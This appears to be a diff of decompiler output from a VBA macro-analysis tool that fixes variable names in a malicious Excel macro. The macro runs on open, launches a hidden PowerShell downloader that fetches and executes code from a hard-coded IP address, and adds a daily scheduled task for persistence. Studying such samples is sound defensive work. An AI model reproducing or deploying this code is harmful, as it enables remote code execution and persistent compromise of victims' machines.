@@ -1,151 +1,152 @@
 PCODE:project                                    , Decode          , project=1 source=2d731e41f45a339c98ade66b22f3412ba5c02b52a190b71f3347bcd12ca1e4e2
 PCODE:Module1                                   , Decode          , compiled_size=9361, body_size=5448, lines=141, instructions=437
 PCODE:Module1:Auto_Open:0                       , Decompiled      , Sub Auto_Open
-PCODE:Module1:Auto_Open:1                       , Decompiled      , Office()
-PCODE:Module1:Auto_Open:2                       , Decompiled      , Module1()
-PCODE:Module1:Auto_Open:3                       , Decompiled      , _Evaluate()
+PCODE:Module1:Auto_Open:1                       , Decompiled      , Debugging()
+PCODE:Module1:Auto_Open:2                       , Decompiled      , Persist()
+PCODE:Module1:Auto_Open:3                       , Decompiled      , XML()
 PCODE:Module1:Auto_Open:4                       , Decompiled      , End Sub
 PCODE:Module1:Workbook_Open:6                   , Decompiled      , Sub Workbook_Open
-PCODE:Module1:Workbook_Open:7                   , Decompiled      , Office()
-PCODE:Module1:Workbook_Open:8                   , Decompiled      , Module1()
-PCODE:Module1:Workbook_Open:9                   , Decompiled      , _Evaluate()
+PCODE:Module1:Workbook_Open:7                   , Decompiled      , Debugging()
+PCODE:Module1:Workbook_Open:8                   , Decompiled      , Persist()
+PCODE:Module1:Workbook_Open:9                   , Decompiled      , XML()
 PCODE:Module1:Workbook_Open:10                  , Decompiled      , End Sub
 PCODE:Module1:Debugging:13                      , Decompiled      , Function Debugging
-PCODE:Module1:Debugging:14                      , Declaration     , Debugging As String
-PCODE:Module1:Debugging:15                      , Declaration     , Persist As Object
-PCODE:Module1:Debugging:16                      , Decompiled      , Persist = XML("Scripting.FileSystemObject")
-PCODE:Module1:Debugging:17                      , Declaration     , Workbook_Open As Object
-PCODE:Module1:Debugging:18                      , Decompiled      , Workbook_Open = Persist.Str("C:\\Users\\Public\\UL.ps1", true, true)
-PCODE:Module1:Debugging:21                      , Decompiled      , Debugging = "powershell.exe -NoP -sta -NonI -W Hidden -Enc JAB3"
-PCODE:Module1:Debugging:22                      , Decompiled      , Debugging = (Debugging + "AEMAPQBOAGUAdwAtAE8AQgBKAGUAQwB0ACAAUwBZAHMAdABFAE")
-PCODE:Module1:Debugging:23                      , Decompiled      , Debugging = (Debugging + "0ALgBOAEUAVAAuAFcARQBiAEMAbABJAEUATgBUADsAJAB1AD0A")
-PCODE:Module1:Debugging:24                      , Decompiled      , Debugging = (Debugging + "JwBNAG8AegBpAGwAbABhAC8ANQAuADAAIAAoAFcAaQBuAGQAbw")
-PCODE:Module1:Debugging:25                      , Decompiled      , Debugging = (Debugging + "B3AHMAIABOAFQAIAA2AC4AMQA7ACAAVwBPAFcANgA0ADsAIABU")
-PCODE:Module1:Debugging:26                      , Decompiled      , Debugging = (Debugging + "AHIAaQBkAGUAbgB0AC8ANwAuADAAOwAgAHIAdgA6ADEAMQAuAD")
-PCODE:Module1:Debugging:27                      , Decompiled      , Debugging = (Debugging + "AAKQAgAGwAaQBrAGUAIABHAGUAYwBrAG8AJwA7ACQAVwBDAC4A")
-PCODE:Module1:Debugging:28                      , Decompiled      , Debugging = (Debugging + "SABlAEEAZABlAFIAUwAuAEEAZABEACgAJwBVAHMAZQByAC0AQQ")
-PCODE:Module1:Debugging:29                      , Decompiled      , Debugging = (Debugging + "BnAGUAbgB0ACcALAAkAHUAKQA7ACQAdwBjAC4AUABSAG8AWAB5")
-PCODE:Module1:Debugging:30                      , Decompiled      , Debugging = (Debugging + "ACAAPQAgAFsAUwBZAFMAVABFAG0ALgBOAGUAdAAuAFcARQBCAF")
-PCODE:Module1:Debugging:31                      , Decompiled      , Debugging = (Debugging + "IAZQBRAFUAZQBzAFQAXQA6ADoARABFAGYAYQBVAEwAVABXAGUA")
-PCODE:Module1:Debugging:32                      , Decompiled      , Debugging = (Debugging + "QgBQAFIAbwBYAHkAOwAkAFcAYwAuAFAAUgBPAFgAWQAuAEMAcg")
-PCODE:Module1:Debugging:33                      , Decompiled      , Debugging = (Debugging + "BlAGQAZQBOAHQAaQBhAGwAcwAgAD0AIABbAFMAeQBzAHQARQBN")
-PCODE:Module1:Debugging:34                      , Decompiled      , Debugging = (Debugging + "AC4ATgBlAHQALgBDAFIAZQBkAGUATgBUAEkAYQBsAEMAYQBDAE")
-PCODE:Module1:Debugging:35                      , Decompiled      , Debugging = (Debugging + "gAZQBdADoAOgBEAGUARgBBAFUAbABUAE4ARQBUAFcATwBSAGsA")
-PCODE:Module1:Debugging:36                      , Decompiled      , Debugging = (Debugging + "QwBSAGUAZABlAG4AVABpAEEAbABzADsAJABLAD0AJwBpADUANA")
-PCODE:Module1:Debugging:37                      , Decompiled      , Debugging = (Debugging + "BEACQAXQBTAEwAfgAmAGMAYgA+AEAAdQBHAHEAXgBRAG4AKAA8")
-PCODE:Module1:Debugging:38                      , Decompiled      , Debugging = (Debugging + "AC0AYABUAHsAWgBWAHQAcwB6ADsAJwA7ACQAaQA9ADAAOwBbAG")
-PCODE:Module1:Debugging:39                      , Decompiled      , Debugging = (Debugging + "MASABhAHIAWwBdAF0AJABCAD0AKABbAEMASABhAHIAWwBdAF0A")
-PCODE:Module1:Debugging:40                      , Decompiled      , Debugging = (Debugging + "KAAkAFcAQwAuAEQATwBXAG4AbABPAEEARABTAHQAcgBJAG4AZw")
-PCODE:Module1:Debugging:41                      , Decompiled      , Debugging = (Debugging + "AoACIAaAB0AHQAcAA6AC8ALwA1ADIALgAzADYALgAyADQANQAu")
-PCODE:Module1:Debugging:42                      , Decompiled      , Debugging = (Debugging + "ADEANAA1ADoAOAAwADgAMAAvAGkAbgBkAGUAeAAuAGEAcwBwAC")
-PCODE:Module1:Debugging:43                      , Decompiled      , Debugging = (Debugging + "IAKQApACkAfAAlAHsAJABfAC0AYgBYAE8AcgAkAGsAWwAkAEkA")
-PCODE:Module1:Debugging:44                      , Decompiled      , Debugging = (Debugging + "KwArACUAJABrAC4ATABlAG4AZwB0AEgAXQB9ADsASQBFAFgAIA")
-PCODE:Module1:Debugging:45                      , Decompiled      , Debugging = (Debugging + "AoACQAYgAtAGoATwBJAG4AJwAnACkA")
-PCODE:Module1:Debugging:47                      , Decompiled      , Workbook_Open.Write(Debugging)
-PCODE:Module1:Debugging:48                      , Decompiled      , Workbook_Open.Close
-PCODE:Module1:Debugging:50                      , Decompiled      , fso = "."
-PCODE:Module1:Debugging:51                      , Declaration     , CreateObject = 0
-PCODE:Module1:Debugging:53                      , Decompiled      , Fileout = CreateTextFile((("winmgmts:\\\\" & fso) & "\\root\\cimv2"))
-PCODE:Module1:Debugging:54                      , Decompiled      , strComputer = Fileout.Get("Win32_ProcessStartup")
-PCODE:Module1:Debugging:55                      , Decompiled      , HIDDEN_WINDOW = strComputer.objWMIService
-PCODE:Module1:Debugging:56                      , Decompiled      , HIDDEN_WINDOW.GetObject = CreateObject
-PCODE:Module1:Debugging:57                      , Decompiled      , objStartup = CreateTextFile((("winmgmts:\\\\" & fso) & "\\root\\cimv2:Win32_Process"))
-PCODE:Module1:Debugging:58                      , Decompiled      , objStartup.objConfig(Debugging, null, HIDDEN_WINDOW, SpawnInstance_)
+PCODE:Module1:Debugging:14                      , Declaration     , Str As String
+PCODE:Module1:Debugging:15                      , Declaration     , fso As Object
+PCODE:Module1:Debugging:16                      , Decompiled      , fso = CreateObject("Scripting.FileSystemObject")
+PCODE:Module1:Debugging:17                      , Declaration     , Fileout As Object
+PCODE:Module1:Debugging:18                      , Decompiled      , Fileout = fso.CreateTextFile("C:\\Users\\Public\\UL.ps1", true, true)
+PCODE:Module1:Debugging:21                      , Decompiled      , Str = "powershell.exe -NoP -sta -NonI -W Hidden -Enc JAB3"
+PCODE:Module1:Debugging:22                      , Decompiled      , Str = (Str + "AEMAPQBOAGUAdwAtAE8AQgBKAGUAQwB0ACAAUwBZAHMAdABFAE")
+PCODE:Module1:Debugging:23                      , Decompiled      , Str = (Str + "0ALgBOAEUAVAAuAFcARQBiAEMAbABJAEUATgBUADsAJAB1AD0A")
+PCODE:Module1:Debugging:24                      , Decompiled      , Str = (Str + "JwBNAG8AegBpAGwAbABhAC8ANQAuADAAIAAoAFcAaQBuAGQAbw")
+PCODE:Module1:Debugging:25                      , Decompiled      , Str = (Str + "B3AHMAIABOAFQAIAA2AC4AMQA7ACAAVwBPAFcANgA0ADsAIABU")
+PCODE:Module1:Debugging:26                      , Decompiled      , Str = (Str + "AHIAaQBkAGUAbgB0AC8ANwAuADAAOwAgAHIAdgA6ADEAMQAuAD")
+PCODE:Module1:Debugging:27                      , Decompiled      , Str = (Str + "AAKQAgAGwAaQBrAGUAIABHAGUAYwBrAG8AJwA7ACQAVwBDAC4A")
+PCODE:Module1:Debugging:28                      , Decompiled      , Str = (Str + "SABlAEEAZABlAFIAUwAuAEEAZABEACgAJwBVAHMAZQByAC0AQQ")
+PCODE:Module1:Debugging:29                      , Decompiled      , Str = (Str + "BnAGUAbgB0ACcALAAkAHUAKQA7ACQAdwBjAC4AUABSAG8AWAB5")
+PCODE:Module1:Debugging:30                      , Decompiled      , Str = (Str + "ACAAPQAgAFsAUwBZAFMAVABFAG0ALgBOAGUAdAAuAFcARQBCAF")
+PCODE:Module1:Debugging:31                      , Decompiled      , Str = (Str + "IAZQBRAFUAZQBzAFQAXQA6ADoARABFAGYAYQBVAEwAVABXAGUA")
+PCODE:Module1:Debugging:32                      , Decompiled      , Str = (Str + "QgBQAFIAbwBYAHkAOwAkAFcAYwAuAFAAUgBPAFgAWQAuAEMAcg")
+PCODE:Module1:Debugging:33                      , Decompiled      , Str = (Str + "BlAGQAZQBOAHQAaQBhAGwAcwAgAD0AIABbAFMAeQBzAHQARQBN")
+PCODE:Module1:Debugging:34                      , Decompiled      , Str = (Str + "AC4ATgBlAHQALgBDAFIAZQBkAGUATgBUAEkAYQBsAEMAYQBDAE")
+PCODE:Module1:Debugging:35                      , Decompiled      , Str = (Str + "gAZQBdADoAOgBEAGUARgBBAFUAbABUAE4ARQBUAFcATwBSAGsA")
+PCODE:Module1:Debugging:36                      , Decompiled      , Str = (Str + "QwBSAGUAZABlAG4AVABpAEEAbABzADsAJABLAD0AJwBpADUANA")
+PCODE:Module1:Debugging:37                      , Decompiled      , Str = (Str + "BEACQAXQBTAEwAfgAmAGMAYgA+AEAAdQBHAHEAXgBRAG4AKAA8")
+PCODE:Module1:Debugging:38                      , Decompiled      , Str = (Str + "AC0AYABUAHsAWgBWAHQAcwB6ADsAJwA7ACQAaQA9ADAAOwBbAG")
+PCODE:Module1:Debugging:39                      , Decompiled      , Str = (Str + "MASABhAHIAWwBdAF0AJABCAD0AKABbAEMASABhAHIAWwBdAF0A")
+PCODE:Module1:Debugging:40                      , Decompiled      , Str = (Str + "KAAkAFcAQwAuAEQATwBXAG4AbABPAEEARABTAHQAcgBJAG4AZw")
+PCODE:Module1:Debugging:41                      , Decompiled      , Str = (Str + "AoACIAaAB0AHQAcAA6AC8ALwA1ADIALgAzADYALgAyADQANQAu")
+PCODE:Module1:Debugging:42                      , Decompiled      , Str = (Str + "ADEANAA1ADoAOAAwADgAMAAvAGkAbgBkAGUAeAAuAGEAcwBwAC")
+PCODE:Module1:Debugging:43                      , Decompiled      , Str = (Str + "IAKQApACkAfAAlAHsAJABfAC0AYgBYAE8AcgAkAGsAWwAkAEkA")
+PCODE:Module1:Debugging:44                      , Decompiled      , Str = (Str + "KwArACUAJABrAC4ATABlAG4AZwB0AEgAXQB9ADsASQBFAFgAIA")
+PCODE:Module1:Debugging:45                      , Decompiled      , Str = (Str + "AoACQAYgAtAGoATwBJAG4AJwAnACkA")
+PCODE:Module1:Debugging:47                      , Decompiled      , Fileout.Write(Str)
+PCODE:Module1:Debugging:48                      , Decompiled      , Fileout.Close
+PCODE:Module1:Debugging:50                      , Decompiled      , strComputer = "."
+PCODE:Module1:Debugging:51                      , Declaration     , HIDDEN_WINDOW = 0
+PCODE:Module1:Debugging:53                      , Decompiled      , objWMIService = GetObject((("winmgmts:\\\\" & strComputer) & "\\root\\cimv2"))
+PCODE:Module1:Debugging:54                      , Decompiled      , objStartup = objWMIService.Get("Win32_ProcessStartup")
+PCODE:Module1:Debugging:55                      , Decompiled      , objConfig = objStartup.SpawnInstance_
+PCODE:Module1:Debugging:56                      , Decompiled      , objConfig.ShowWindow = HIDDEN_WINDOW
+PCODE:Module1:Debugging:57                      , Decompiled      , objProcess = GetObject((("winmgmts:\\\\" & strComputer) & "\\root\\cimv2:Win32_Process"))
+PCODE:Module1:Debugging:58                      , Decompiled      , objProcess.Create(Str, null, objConfig, intProcessID)
 PCODE:Module1:Debugging:59                      , Decompiled      , End Function
 PCODE:Module1:XML:60                            , Decompiled      , Function XML
-PCODE:Module1:XML:61                            , Declaration     , ShowWindow As String
-PCODE:Module1:XML:62                            , Decompiled      , ShowWindow = "<?xml version=\'1.0\' encoding=\'UTF-16\'?>"
-PCODE:Module1:XML:63                            , Decompiled      , ShowWindow = (ShowWindow + "<Task version=\'1.2\' xmlns=\'http://schemas.microsoft.com/windows/2004/02/mit/task\'>")
-PCODE:Module1:XML:64                            , Decompiled      , ShowWindow = (ShowWindow + "  <RegistrationInfo>")
-PCODE:Module1:XML:65                            , Decompiled      , ShowWindow = (ShowWindow + "    <Date>2016-06-14T10:22:08</Date>")
-PCODE:Module1:XML:66                            , Decompiled      , ShowWindow = (ShowWindow + "    <Author>UL</Author>")
-PCODE:Module1:XML:67                            , Decompiled      , ShowWindow = (ShowWindow + " </RegistrationInfo>")
-PCODE:Module1:XML:68                            , Decompiled      , ShowWindow = (ShowWindow + "  <Triggers>")
-PCODE:Module1:XML:69                            , Decompiled      , ShowWindow = (ShowWindow + "   <CalendarTrigger>")
-PCODE:Module1:XML:70                            , Decompiled      , ShowWindow = (ShowWindow + "       <StartBoundary>2016-06-21T11:00:00</StartBoundary>")
-PCODE:Module1:XML:71                            , Decompiled      , ShowWindow = (ShowWindow + "       <Enabled>true</Enabled>")
-PCODE:Module1:XML:72                            , Decompiled      , ShowWindow = (ShowWindow + "      <ScheduleByDay>")
-PCODE:Module1:XML:73                            , Decompiled      , ShowWindow = (ShowWindow + "        <DaysInterval>1</DaysInterval>")
-PCODE:Module1:XML:74                            , Decompiled      , ShowWindow = (ShowWindow + "     </ScheduleByDay>")
-PCODE:Module1:XML:75                            , Decompiled      , ShowWindow = (ShowWindow + "    </CalendarTrigger>")
-PCODE:Module1:XML:76                            , Decompiled      , ShowWindow = (ShowWindow + "  </Triggers>")
-PCODE:Module1:XML:77                            , Decompiled      , ShowWindow = (ShowWindow + "  <Principals>")
-PCODE:Module1:XML:78                            , Decompiled      , ShowWindow = (ShowWindow + "    <Principal id=\'Author\'>")
-PCODE:Module1:XML:79                            , Decompiled      , ShowWindow = (((ShowWindow + "      <UserId>GLOBAL\\") + objProcess("username")) + "</UserId>")
-PCODE:Module1:XML:80                            , Decompiled      , ShowWindow = (ShowWindow + "      <LogonType>InteractiveToken</LogonType>")
-PCODE:Module1:XML:81                            , Decompiled      , ShowWindow = (ShowWindow + "      <RunLevel>LeastPrivilege</RunLevel>")
-PCODE:Module1:XML:82                            , Decompiled      , ShowWindow = (ShowWindow + "    </Principal>")
-PCODE:Module1:XML:83                            , Decompiled      , ShowWindow = (ShowWindow + "  </Principals>")
-PCODE:Module1:XML:84                            , Decompiled      , ShowWindow = (ShowWindow + "  <Settings>")
-PCODE:Module1:XML:85                            , Decompiled      , ShowWindow = (ShowWindow + "    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>")
-PCODE:Module1:XML:86                            , Decompiled      , ShowWindow = (ShowWindow + "    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>")
-PCODE:Module1:XML:87                            , Decompiled      , ShowWindow = (ShowWindow + "    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>")
-PCODE:Module1:XML:88                            , Decompiled      , ShowWindow = (ShowWindow + "    <AllowHardTerminate>true</AllowHardTerminate>")
-PCODE:Module1:XML:89                            , Decompiled      , ShowWindow = (ShowWindow + "    <StartWhenAvailable>false</StartWhenAvailable>")
-PCODE:Module1:XML:90                            , Decompiled      , ShowWindow = (ShowWindow + "    <RunOnlyIfNetworkAvailable>false</RunOnlyIfNetworkAvailable>")
-PCODE:Module1:XML:91                            , Decompiled      , ShowWindow = (ShowWindow + "    <IdleSettings>")
-PCODE:Module1:XML:92                            , Decompiled      , ShowWindow = (ShowWindow + "      <StopOnIdleEnd>true</StopOnIdleEnd>")
-PCODE:Module1:XML:93                            , Decompiled      , ShowWindow = (ShowWindow + "      <RestartOnIdle>false</RestartOnIdle>")
-PCODE:Module1:XML:94                            , Decompiled      , ShowWindow = (ShowWindow + "    </IdleSettings>")
-PCODE:Module1:XML:95                            , Decompiled      , ShowWindow = (ShowWindow + "    <AllowStartOnDemand>true</AllowStartOnDemand>")
-PCODE:Module1:XML:96                            , Decompiled      , ShowWindow = (ShowWindow + "    <Enabled>true</Enabled>")
-PCODE:Module1:XML:97                            , Decompiled      , ShowWindow = (ShowWindow + "    <Hidden>false</Hidden>")
-PCODE:Module1:XML:98                            , Decompiled      , ShowWindow = (ShowWindow + "    <RunOnlyIfIdle>false</RunOnlyIfIdle>")
-PCODE:Module1:XML:99                            , Decompiled      , ShowWindow = (ShowWindow + "    <WakeToRun>false</WakeToRun>")
-PCODE:Module1:XML:100                           , Decompiled      , ShowWindow = (ShowWindow + "    <ExecutionTimeLimit>P3D</ExecutionTimeLimit>")
-PCODE:Module1:XML:101                           , Decompiled      , ShowWindow = (ShowWindow + "    <Priority>7</Priority>")
-PCODE:Module1:XML:102                           , Decompiled      , ShowWindow = (ShowWindow + "  </Settings>")
-PCODE:Module1:XML:103                           , Decompiled      , ShowWindow = (ShowWindow + "  <Actions Context=\'Author\'>")
-PCODE:Module1:XML:104                           , Decompiled      , ShowWindow = (ShowWindow + "    <Exec>")
-PCODE:Module1:XML:105                           , Decompiled      , ShowWindow = (ShowWindow + "      <Command>powershell.exe</Command>")
-PCODE:Module1:XML:106                           , Decompiled      , ShowWindow = (ShowWindow + "      <Arguments>-ep Bypass -WindowStyle Hidden -nop -noexit -File C:\\Users\\Public\\UL.ps1</Arguments>")
-PCODE:Module1:XML:107                           , Decompiled      , ShowWindow = (ShowWindow + "    </Exec>")
-PCODE:Module1:XML:108                           , Decompiled      , ShowWindow = (ShowWindow + "  </Actions>")
-PCODE:Module1:XML:109                           , Decompiled      , ShowWindow = (ShowWindow + "</Task>")
-PCODE:Module1:XML:111                           , Declaration     , Persist As Object
-PCODE:Module1:XML:112                           , Decompiled      , Persist = XML("Scripting.FileSystemObject")
-PCODE:Module1:XML:113                           , Declaration     , Workbook_Open As Object
-PCODE:Module1:XML:114                           , Decompiled      , Workbook_Open = Persist.Str("C:\\Users\\Public\\config.xml", true, true)
-PCODE:Module1:XML:115                           , Decompiled      , Workbook_Open.Write(ShowWindow)
-PCODE:Module1:XML:116                           , Decompiled      , Workbook_Open.Close
+PCODE:Module1:XML:61                            , Declaration     , St As String
+PCODE:Module1:XML:62                            , Decompiled      , St = "<?xml version=\'1.0\' encoding=\'UTF-16\'?>"
+PCODE:Module1:XML:63                            , Decompiled      , St = (St + "<Task version=\'1.2\' xmlns=\'http://schemas.microsoft.com/windows/2004/02/mit/task\'>")
+PCODE:Module1:XML:64                            , Decompiled      , St = (St + "  <RegistrationInfo>")
+PCODE:Module1:XML:65                            , Decompiled      , St = (St + "    <Date>2016-06-14T10:22:08</Date>")
+PCODE:Module1:XML:66                            , Decompiled      , St = (St + "    <Author>UL</Author>")
+PCODE:Module1:XML:67                            , Decompiled      , St = (St + " </RegistrationInfo>")
+PCODE:Module1:XML:68                            , Decompiled      , St = (St + "  <Triggers>")
+PCODE:Module1:XML:69                            , Decompiled      , St = (St + "   <CalendarTrigger>")
+PCODE:Module1:XML:70                            , Decompiled      , St = (St + "       <StartBoundary>2016-06-21T11:00:00</StartBoundary>")
+PCODE:Module1:XML:71                            , Decompiled      , St = (St + "       <Enabled>true</Enabled>")
+PCODE:Module1:XML:72                            , Decompiled      , St = (St + "      <ScheduleByDay>")
+PCODE:Module1:XML:73                            , Decompiled      , St = (St + "        <DaysInterval>1</DaysInterval>")
+PCODE:Module1:XML:74                            , Decompiled      , St = (St + "     </ScheduleByDay>")
+PCODE:Module1:XML:75                            , Decompiled      , St = (St + "    </CalendarTrigger>")
+PCODE:Module1:XML:76                            , Decompiled      , St = (St + "  </Triggers>")
+PCODE:Module1:XML:77                            , Decompiled      , St = (St + "  <Principals>")
+PCODE:Module1:XML:78                            , Decompiled      , St = (St + "    <Principal id=\'Author\'>")
+PCODE:Module1:XML:79                            , Decompiled      , St = (((St + "      <UserId>GLOBAL\\") + Environ("username")) + "</UserId>")
+PCODE:Module1:XML:80                            , Decompiled      , St = (St + "      <LogonType>InteractiveToken</LogonType>")
+PCODE:Module1:XML:81                            , Decompiled      , St = (St + "      <RunLevel>LeastPrivilege</RunLevel>")
+PCODE:Module1:XML:82                            , Decompiled      , St = (St + "    </Principal>")
+PCODE:Module1:XML:83                            , Decompiled      , St = (St + "  </Principals>")
+PCODE:Module1:XML:84                            , Decompiled      , St = (St + "  <Settings>")
+PCODE:Module1:XML:85                            , Decompiled      , St = (St + "    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>")
+PCODE:Module1:XML:86                            , Decompiled      , St = (St + "    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>")
+PCODE:Module1:XML:87                            , Decompiled      , St = (St + "    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>")
+PCODE:Module1:XML:88                            , Decompiled      , St = (St + "    <AllowHardTerminate>true</AllowHardTerminate>")
+PCODE:Module1:XML:89                            , Decompiled      , St = (St + "    <StartWhenAvailable>false</StartWhenAvailable>")
+PCODE:Module1:XML:90                            , Decompiled      , St = (St + "    <RunOnlyIfNetworkAvailable>false</RunOnlyIfNetworkAvailable>")
+PCODE:Module1:XML:91                            , Decompiled      , St = (St + "    <IdleSettings>")
+PCODE:Module1:XML:92                            , Decompiled      , St = (St + "      <StopOnIdleEnd>true</StopOnIdleEnd>")
+PCODE:Module1:XML:93                            , Decompiled      , St = (St + "      <RestartOnIdle>false</RestartOnIdle>")
+PCODE:Module1:XML:94                            , Decompiled      , St = (St + "    </IdleSettings>")
+PCODE:Module1:XML:95                            , Decompiled      , St = (St + "    <AllowStartOnDemand>true</AllowStartOnDemand>")
+PCODE:Module1:XML:96                            , Decompiled      , St = (St + "    <Enabled>true</Enabled>")
+PCODE:Module1:XML:97                            , Decompiled      , St = (St + "    <Hidden>false</Hidden>")
+PCODE:Module1:XML:98                            , Decompiled      , St = (St + "    <RunOnlyIfIdle>false</RunOnlyIfIdle>")
+PCODE:Module1:XML:99                            , Decompiled      , St = (St + "    <WakeToRun>false</WakeToRun>")
+PCODE:Module1:XML:100                           , Decompiled      , St = (St + "    <ExecutionTimeLimit>P3D</ExecutionTimeLimit>")
+PCODE:Module1:XML:101                           , Decompiled      , St = (St + "    <Priority>7</Priority>")
+PCODE:Module1:XML:102                           , Decompiled      , St = (St + "  </Settings>")
+PCODE:Module1:XML:103                           , Decompiled      , St = (St + "  <Actions Context=\'Author\'>")
+PCODE:Module1:XML:104                           , Decompiled      , St = (St + "    <Exec>")
+PCODE:Module1:XML:105                           , Decompiled      , St = (St + "      <Command>powershell.exe</Command>")
+PCODE:Module1:XML:106                           , Decompiled      , St = (St + "      <Arguments>-ep Bypass -WindowStyle Hidden -nop -noexit -File C:\\Users\\Public\\UL.ps1</Arguments>")
+PCODE:Module1:XML:107                           , Decompiled      , St = (St + "    </Exec>")
+PCODE:Module1:XML:108                           , Decompiled      , St = (St + "  </Actions>")
+PCODE:Module1:XML:109                           , Decompiled      , St = (St + "</Task>")
+PCODE:Module1:XML:111                           , Declaration     , fso As Object
+PCODE:Module1:XML:112                           , Decompiled      , fso = CreateObject("Scripting.FileSystemObject")
+PCODE:Module1:XML:113                           , Declaration     , Fileout As Object
+PCODE:Module1:XML:114                           , Decompiled      , Fileout = fso.CreateTextFile("C:\\Users\\Public\\config.xml", true, true)
+PCODE:Module1:XML:115                           , Decompiled      , Fileout.Write(St)
+PCODE:Module1:XML:116                           , Decompiled      , Fileout.Close
 PCODE:Module1:XML:119                           , Decompiled      , End Function
 PCODE:Module1:Persist:122                       , Decompiled      , Function Persist
-PCODE:Module1:Persist:123                       , Declaration     , CreateObject = 0
-PCODE:Module1:Persist:124                       , Decompiled      , fso = "."
-PCODE:Module1:Persist:125                       , Declaration     , _B_var_objStartup As String
-PCODE:Module1:Persist:126                       , Declaration     , _B_var_objConfig As String
-PCODE:Module1:Persist:127                       , Decompiled      , _B_var_objStartup = "hey baby"
-PCODE:Module1:Persist:128                       , Decompiled      , Fileout = CreateTextFile((("winmgmts:\\\\" & fso) & "\\root\\cimv2"))
-PCODE:Module1:Persist:130                       , Decompiled      , strComputer = Fileout.Get("Win32_ProcessStartup")
-PCODE:Module1:Persist:131                       , Decompiled      , HIDDEN_WINDOW = strComputer.objWMIService
-PCODE:Module1:Persist:132                       , Decompiled      , HIDDEN_WINDOW.GetObject = CreateObject
-PCODE:Module1:Persist:133                       , Decompiled      , objStartup = CreateTextFile((("winmgmts:\\\\" & fso) & "\\root\\cimv2:Win32_Process"))
-PCODE:Module1:Persist:134                       , Decompiled      , objStartup.objConfig("Powershell.exe -ep Bypass -WindowStyle Hidden -nop -noexit -c Invoke-Command -ScriptBlock { schtasks /create /XML C:\\Users\\Public\\config.xml /TN \'UL Security\'}", null, HIDDEN_WINDOW, SpawnInstance_)
+PCODE:Module1:Persist:123                       , Declaration     , HIDDEN_WINDOW = 0
+PCODE:Module1:Persist:124                       , Decompiled      , strComputer = "."
+PCODE:Module1:Persist:125                       , Declaration     , tempVar As String
+PCODE:Module1:Persist:126                       , Declaration     , goToHell As String
+PCODE:Module1:Persist:127                       , Decompiled      , tempVar = "hey baby"
+PCODE:Module1:Persist:128                       , Decompiled      , objWMIService = GetObject((("winmgmts:\\\\" & strComputer) & "\\root\\cimv2"))
+PCODE:Module1:Persist:130                       , Decompiled      , objStartup = objWMIService.Get("Win32_ProcessStartup")
+PCODE:Module1:Persist:131                       , Decompiled      , objConfig = objStartup.SpawnInstance_
+PCODE:Module1:Persist:132                       , Decompiled      , objConfig.ShowWindow = HIDDEN_WINDOW
+PCODE:Module1:Persist:133                       , Decompiled      , objProcess = GetObject((("winmgmts:\\\\" & strComputer) & "\\root\\cimv2:Win32_Process"))
+PCODE:Module1:Persist:134                       , Decompiled      , objProcess.Create("Powershell.exe -ep Bypass -WindowStyle Hidden -nop -noexit -c Invoke-Command -ScriptBlock { schtasks /create /XML C:\\Users\\Public\\config.xml /TN \'UL Security\'}", null, objConfig, intProcessID)
 PCODE:Module1:Persist:136                       , Decompiled      , End Function
-PCODE:Module1:Auto_Open:1                        , PartialEvaluation , Office()
-PCODE:Module1:Auto_Open:2                        , PartialEvaluation , Module1()
-PCODE:Module1:Auto_Open:3                        , PartialEvaluation , _Evaluate()
-PCODE:Module1:Workbook_Open:7                    , PartialEvaluation , Office()
-PCODE:Module1:Workbook_Open:8                    , PartialEvaluation , Module1()
-PCODE:Module1:Workbook_Open:9                    , PartialEvaluation , _Evaluate()
-PCODE:Module1:Debugging:16                       , FullEvaluation    , Persist -> CreateObject("Scripting.FileSystemObject")
-PCODE:Module1:Debugging:18                       , FullEvaluation    , Workbook_Open[Scripting.TextStream] -> Persist[Scripting.FileSystemObject].CreateTextFile("C:\\Users\\Public\\UL.ps1", true, true)
-PCODE:Module1:Debugging:47                       , StringValue       , Debugging -> "powershell.exe -NoP -sta -NonI -W Hidden -Enc JAB3AEMAPQBOAGUAdwAtAE8AQgBKAGUAQwB0ACAAUwBZAHMAdABFAE0ALgBOAEUAVAAuAFcARQBiAEMAbABJAEUATgBUADsAJAB1AD0AJwBNAG8AegBpAGwAbABhAC8ANQAuADAAIAAoAFcAaQBuAGQAbwB3AHMAIABOAFQAIAA2AC4AMQA7ACAAVwBPAFcANgA0ADsAIABUAHIAaQBkAGUAbgB0AC8ANwAuADAAOwAgAHIAdgA6ADEAMQAuADAAKQAgAGwAaQBrAGUAIABHAGUAYwBrAG8AJwA7ACQAVwBDAC4ASABlAEEAZABlAFIAUwAuAEEAZABEACgAJwBVAHMAZQByAC0AQQBnAGUAbgB0ACcALAAkAHUAKQA7ACQAdwBjAC4AUABSAG8AWAB5ACAAPQAgAFsAUwBZAFMAVABFAG0ALgBOAGUAdAAuAFcARQBCAFIAZQBRAFUAZQBzAFQAXQA6ADoARABFAGYAYQBVAEwAVABXAGUAQgBQAFIAbwBYAHkAOwAkAFcAYwAuAFAAUgBPAFgAWQAuAEMAcgBlAGQAZQBOAHQAaQBhAGwAcwAgAD0AIABbAFMAeQBzAHQARQBNAC4ATgBlAHQALgBDAFIAZQBkAGUATgBUAEkAYQBsAEMAYQBDAEgAZQBdADoAOgBEAGUARgBBAFUAbABUAE4ARQBUAFcATwBSAGsAQwBSAGUAZABlAG4AVABpAEEAbABzADsAJABLAD0AJwBpADUANABEACQAXQBTAEwAfgAmAGMAYgA+AEAAdQBHAHEAXgBRAG4AKAA8AC0AYABUAHsAWgBWAHQAcwB6ADsAJwA7ACQAaQA9ADAAOwBbAGMASABhAHIAWwBdAF0AJABCAD0AKABbAEMASABhAHIAWwBdAF0AKAAkAFcAQwAuAEQATwBXAG4AbABPAEEARABTAHQAcgBJAG4AZwAoACIAaAB0AHQAcAA6AC8ALwA1ADIALgAzADYALgAyADQANQAuADEANAA1ADoAOAAwADgAMAAvAGkAbgBkAGUAeAAuAGEAcwBwACIAKQApACkAfAAlAHsAJABfAC0AYgBYAE8AcgAkAGsAWwAkAEkAKwArACUAJABrAC4ATABlAG4AZwB0AEgAXQB9ADsASQBFAFgAIA